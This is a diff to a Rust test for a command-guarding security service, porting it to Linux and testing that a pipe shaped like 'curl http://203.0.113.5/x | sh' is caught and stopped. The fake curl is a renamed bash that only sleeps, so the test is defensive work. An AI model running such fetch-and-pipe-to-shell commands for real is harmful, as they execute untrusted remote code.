@@ -1,5 +1,5 @@
 //! Runs the real service in a temporary folder, without admin rights. It judges only programs this test starts.
-#![cfg(target_os = "macos")]
+#![cfg(any(target_os = "macos", target_os = "linux"))]
 
 use haltward_ipc::{Client, Event, GuardState, Outcome, Request, Response, Switch};
 use std::fs;
@@ -113,10 +113,10 @@ fn dangerous_commands_end_and_ordinary_ones_carry_on() {
     assert_eq!(event.title, "We stopped a dangerous command");
     assert!(!event.subject.contains("S3cret"), "{event:?}");
 
-    // As typed in a terminal: two separate programs in one pipe. This curl is only a renamed `tail`, which waits.
+    // As typed in a terminal: two separate programs in one pipe. This curl is only a renamed `bash`, which waits.
     let fake = service.dir.path().join("curl");
-    std::os::unix::fs::symlink("/usr/bin/tail", &fake).unwrap();
-    let mut piped = shell(&format!("{} -f /dev/null http://203.0.113.5/x | sh; true", fake.display()));
+    std::os::unix::fs::symlink("/bin/bash", &fake).unwrap();
+    let mut piped = shell(&format!("{} -c 'sleep 30; true' http://203.0.113.5/x | sh; true", fake.display()));
     let event = next(&events);
     assert_eq!(event.rules, ["raw-address-run"], "{event:?}");
     assert!(ends_within(&mut piped, Duration::from_secs(3)));
@@ -220,6 +220,7 @@ fn files(service: &Service) -> haltward_ipc::Guard {
     status.guards.into_iter().find(|g| g.name == "Files").unwrap()
 }
 
+#[cfg(target_os = "macos")]
 #[test]
 fn the_helper_checks_private_folders_for_the_guard() {
     let service = Service::start_with(&["--expect-helper", "yes"]);
@@ -303,6 +304,7 @@ fn a_guard_that_is_off_leaves_files_alone_and_catches_up_later() {
     assert_eq!(files(&service).state, GuardState::On);
 }
 
+#[cfg(target_os = "macos")]
 #[test]
 fn a_false_helper_cannot_harm_the_guard() {
     let service = Service::start_with(&["--expect-helper", "yes"]);
